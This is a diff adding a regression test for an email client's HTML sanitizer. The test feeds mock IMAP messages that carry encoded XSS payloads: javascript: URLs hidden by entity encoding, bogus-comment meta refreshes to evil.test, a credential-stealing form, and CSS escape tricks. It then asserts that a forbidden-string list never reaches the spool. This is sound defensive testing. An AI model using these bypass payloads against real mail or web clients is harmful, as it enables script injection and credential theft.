@@ -932,4 +932,154 @@ describe("RS #580: Enterprise Email MIME v2, HTML Spool, Zero-XSS Sanitizer, cid
       await dGc.stop();
     }
   });
+  test("4. R2 regression (B3/B4/N3): bogus-comment/meta zero-click, entity-encoded style, CSS backslash escapes, nested url(), bare numeric entities & control chars never reach the spool", async () => {
+    const dataDir = join(tmpRoot, "case4-r2");
+    mkdirSync(dataDir, { recursive: true });
+    createBaseDb(dataDir).close();
+
+    const imap = new SimpleMockImap("user@rsale.test", "secret-pass-580");
+    const imapPort = await imap.start();
+
+    const payloads: Array<{ id: string; html: string; keep: string[] }> = [
+      {
+        // B3: `<!x ">` is a bogus comment that ends at the FIRST '>' (quotes are irrelevant)
+        id: "b3-bogus",
+        keep: ["KEEP_B3A"],
+        html:
+          '<p>KEEP_B3A</p><!x "> <script>window.pwn=1</script><img src=x onerror=alert(1)>' +
+          '<meta http-equiv=refresh content="0;url=https://evil.test/r">' +
+          '<a href="&#106;avascript:alert(1)">L1</a>' +
+          '<img src="data:image/svg+xml,<svg onload=alert(2)>">' +
+          '<form action=https://evil.test/steal><input name=pw>',
+      },
+      {
+        // B3: zero-click meta refresh hidden behind a bogus comment + quoted '>' (quote left open at EOF)
+        id: "b3-zero-click",
+        keep: ["KEEP_B3B"],
+        html:
+          "<p>KEEP_B3B</p><!x \"> <meta name='>' http-equiv='refresh' content='0;url=https://evil.test/zero-click' a=\">",
+      },
+      {
+        // B3: every <meta> goes, with or without http-equiv; same quote trick with a closed quote
+        id: "b3-meta",
+        keep: ["KEEP_B3C", "KEEP_B3D"],
+        html:
+          "<p>KEEP_B3C</p><meta name='>' http-equiv='refresh' content='0;url=https://evil.test/zc2' a=\"x\">" +
+          '<meta name="viewport" content="width=device-width"><meta charset="utf-8"><p>KEEP_B3D</p><!DOCTYPE html><![CDATA[ x ]]>',
+      },
+      {
+        // B4.1: HTML entities inside style="..." are decoded before the CSS sanitizer runs
+        id: "b4-style-entity",
+        keep: ["KEEP_B4A", "color:red"],
+        html:
+          '<p style="position&#58;fixed;top:0">KEEP_B4A</p>' +
+          '<p style="behavior&#58;url(x.htc);color:red">B</p>' +
+          '<p style="width:expr&#101;ssion(alert(1));color:blue">C</p>' +
+          '<p style="position&#x3a;absolute">D</p>' +
+          '<p style="position&colon;fixed">E</p>' +
+          '<p style="pos&amp;#105;tion:fixed">F</p>' +
+          '<p style="background:url(&#106;avascript:alert(9))">G</p>',
+      },
+      {
+        // B4.2: CSS backslash escapes + nested parens in url()
+        id: "b4-css-escape",
+        keep: ["KEEP_B4B", "color:navy"],
+        html:
+          "<p>KEEP_B4B</p><style>.a{pos\\69tion: fixed; color:green} \\40import url(https://evil.test/i.css);" +
+          " .b{background-image:url(javascript:alert(2)); color:navy} .c{p\\osition:fixed} .d{position\\3a fixed}" +
+          " .e{beh\\61vior:url(x.htc)} .f{expr\\65ssion(alert(3))} .g{background:url(javascript\\3a alert(4))}" +
+          " .h{pos\\000069tion:absolute}</style>" +
+          '<p style="pos\\69tion:fixed;\\40import;color:green">S</p>',
+      },
+      {
+        // B4.3: numeric references without the closing ';'
+        id: "b4-bare-numeric",
+        keep: ["https://ok.example/p"],
+        html:
+          '<a href="&#106avascript:alert(1)">N1</a><a href="&#x6a&#x61vascript:alert(2)">N2</a>' +
+          '<img src="&#x6a;avascript:alert(3)"><a href="jav&#9ascript:alert(4)">N4</a>' +
+          '<a href="&#0000106avascript:alert(5)">N5</a><a href="https://ok.example/p">KEEP_B4C</a>',
+      },
+      {
+        // N3: control characters (entities + raw) never reach the spool (no tofu boxes)
+        id: "n3-ctl",
+        keep: ["KEEP_N3", "ok"],
+        html: "<p>KEEP_N3 &#x8;&#8;&#0;&#127;&#x9F;&#150 &#x1;&#x1F; ok \x08\x01\x7f\u0085 end</p>",
+      },
+    ];
+
+    payloads.forEach((p, k) => {
+      const raw = [
+        `From: attacker${k}@evil.example`,
+        "To: user@rsale.test",
+        `Subject: R2 ${p.id}`,
+        "Date: Wed, 23 Dec 2026 10:00:00 +0700",
+        `Message-ID: <r2-${p.id}@evil.example>`,
+        "MIME-Version: 1.0",
+        "Content-Type: text/html; charset=UTF-8",
+        "Content-Transfer-Encoding: base64",
+        "",
+        Buffer.from(p.html, "utf8").toString("base64"),
+        "",
+      ].join("\r\n");
+      imap.addMail(k + 1, raw);
+    });
+
+    const worker = new NdjsonClient(emailBin, ["--data-dir", dataDir, "--secret-store", "file", "--stdio"]);
+    try {
+      const saved = await worker.call("email.save", {
+        fromEmail: "user@rsale.test",
+        fromName: "User RSale",
+        smtpHost: "127.0.0.1",
+        smtpPort: 2525,
+        smtpSecurity: "NONE",
+        smtpUsername: "user@rsale.test",
+        password: "secret-pass-580",
+        imapEnabled: true,
+        imapHost: "127.0.0.1",
+        imapPort,
+        imapSecurity: "NONE",
+        imapUsername: "user@rsale.test",
+      });
+      expect(saved.err).toBeUndefined();
+      const syncRes = await worker.call("email.syncNow", { accountId: saved.ok.channelAccountId });
+      expect(syncRes.err).toBeUndefined();
+      expect(syncRes.ok.fetchedMessages).toBe(payloads.length);
+
+      const db = new Database(join(dataDir, "rustsale.db"), { readonly: true });
+      const forbidden = [
+        "<script", "window.pwn", "onerror", "onload", "onclick", "<form", "<meta", "http-equiv", "javascript:", "vbscript:",
+        "data:image/svg+xml", "position:fixed", "position: fixed", "position:absolute", "position: absolute", "@import",
+        "behavior", "expression", "evil.test", "alert(", "none)", "&#x8;", "&#8;", "&#0;", "&#127", "&#x9f", "&#150",
+        "&#x1;", "&#x1f", "<!", "&#106", "&#x6a",
+      ];
+      const spools: Record<string, string> = {};
+      for (const p of payloads) {
+        const row = db.query("SELECT content_json FROM messages WHERE provider_message_id = ?").get(`<r2-${p.id}@evil.example>`) as any;
+        expect(row).toBeTruthy();
+        const cj = JSON.parse(row.content_json);
+        expect(cj.hasHtml).toBe(true);
+        expect(cj.htmlSpoolPath).toMatch(/^email-html-spool\/[0-9a-f]{64}\.html$/);
+        const html = readFileSync(join(dataDir, cj.htmlSpoolPath), "utf8");
+        spools[p.id] = html;
+        const lower = html.toLowerCase();
+        for (const bad of forbidden) {
+          expect(lower.includes(bad), `${p.id}: spool must not contain ${JSON.stringify(bad)}\n${html}`).toBe(false);
+        }
+        // no C0/DEL/C1 control characters at all (tofu boxes)
+        expect(/[\x00-\x08\x0b\x0e-\x1f\x7f-\x9f]/.test(html), `${p.id}: control char in spool`).toBe(false);
+        for (const keep of p.keep) {
+          expect(html.includes(keep), `${p.id}: spool must keep ${JSON.stringify(keep)}\n${html}`).toBe(true);
+        }
+      }
+      // benign link survives, dangerous hrefs lose only the attribute
+      expect(spools["b4-bare-numeric"]).toContain('<a href="https://ok.example/p">KEEP_B4C</a>');
+      // the style element can never be closed early by a decoded CSS escape
+      expect(spools["b4-css-escape"].match(/<\/style>/gi)?.length).toBe(1);
+      db.close();
+    } finally {
+      await worker.stop();
+      await imap.stop();
+    }
+  });
 });
